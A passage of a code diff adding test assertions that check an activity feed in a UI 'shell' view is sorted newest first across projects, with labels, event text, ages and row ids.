+	// newest first across projects, each row carrying its own project's label
+	expect(v.shell.activity.map((r) => [r.project, r.event, r.detail, r.age])).toEqual([["alphb", "hello", "", "1m"], ["alpha", "Landed", "leaf", "5m"], ["alphb", "Warning", "careful", "1h"]]); // words without an issue title: the row's own text
+	expect(v.shell.activity[0].id).toBe(`/x/alphb\n${min(1)}`);
+	expect(v.shell.more.activity).toBe(0);
+});
